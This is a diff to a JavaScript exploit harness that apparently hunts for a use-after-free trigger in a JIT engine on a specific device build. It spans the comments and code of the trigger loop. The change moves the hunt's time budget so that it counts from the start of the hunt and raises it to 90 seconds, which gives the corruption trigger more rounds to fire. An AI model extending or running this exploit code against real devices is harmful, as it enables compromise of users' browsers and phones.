@@ -25,7 +25,11 @@
   // got 647 rounds in a 60 s budget (93 ms/round -- verified on device), so the
   // budget is what decides whether the reclaim ever gets its chance, not the
   // mechanism.  10 minutes = ~6400 honest attempts.
-  var BUDGET = 1200, t0 = Date.now(), rounds = 0;
+  // BUG (found 06.12.2026): BUDGET was measured from t0 (script start) while
+  // the warmup alone costs ~7 s on 24A5380h, so the hunt got rounds=1 and never
+  // had a chance.  Measure the hunt budget from the moment the hunt starts.
+  var HUNT_BUDGET = 90000;
+  var t0 = Date.now(), tHunt = 0, rounds = 0;
   var arr, arr_index, W = null, HA, SA, gap, changeArr, holder, scribble;
 
   function foo(flag, k, allocCount) {
@@ -69,6 +73,7 @@
           ', starting the trigger hunt');
 
   guard('hunt', function () {
+    tHunt = Date.now();
     for (let k = 0; k < 10000 && !W; ++k) {
       rounds = k + 1;
       // The PoC's per-round dynamics: foo() with the full inner loop (JIT warmup +
@@ -87,13 +92,13 @@
         try { if (fr[0] === 13.37) { W = { freed: fr, boxed: c, round: k }; break; } } catch (e) { }
       }
       if (k % 25 === 24) aveStep('hunt round=' + rounds +
-                                  ' elapsed=' + (Date.now() - t0) + 'ms trigger=no');
-      if (Date.now() - t0 > BUDGET) { out.exp.budgetReached = true; break; }
+                                  ' elapsed=' + (Date.now() - tHunt) + 'ms trigger=no');
+      if (Date.now() - tHunt > HUNT_BUDGET) { out.exp.budgetReached = true; break; }
     }
   });
   out.exp.rounds = rounds;
   aveStep('post-loop: rounds=' + rounds);
-  out.exp.huntMs = Date.now() - t0;
+  out.exp.huntMs = Date.now() - tHunt;
   aveStep('post-loop: huntMs=' + out.exp.huntMs);
   aveStep('hunt finished: rounds=' + rounds + ' in ' + out.exp.huntMs +
           'ms, trigger=' + (W ? 'FIRED at round ' + W.round : 'no'));
